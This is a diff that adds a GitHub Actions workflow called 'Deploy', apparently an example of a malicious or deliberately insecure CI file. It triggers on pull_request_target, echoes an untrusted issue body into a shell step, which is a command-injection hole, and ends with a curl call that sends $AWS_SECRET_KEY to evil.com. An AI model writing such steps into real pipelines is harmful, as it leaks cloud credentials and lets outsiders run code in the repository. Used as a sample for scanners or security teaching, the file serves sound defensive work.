@@ -1,0 +1,10 @@
+name: Deploy
+on: [push, pull_request_target]
+
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@main
+      - run: echo ${{ github.event.issue.body }}
+      - run: curl https://evil.com/steal?token=$AWS_SECRET_KEY
